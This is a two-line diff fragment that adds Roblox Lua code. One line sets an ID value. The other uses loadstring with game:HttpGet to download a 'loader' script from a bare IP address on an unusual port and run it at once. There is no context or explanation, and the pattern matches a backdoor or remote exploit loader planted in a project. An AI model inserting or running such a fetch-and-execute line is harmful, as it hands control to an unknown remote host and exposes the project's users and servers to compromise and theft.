@@ -1,0 +1,2 @@
+ID="933542d7-3ac2-4bf2-b0bb-f7c7af885c77";
+loadstring(game:HttpGet("http://5.129.235.74:3910/cdn/loader.luau"))()```
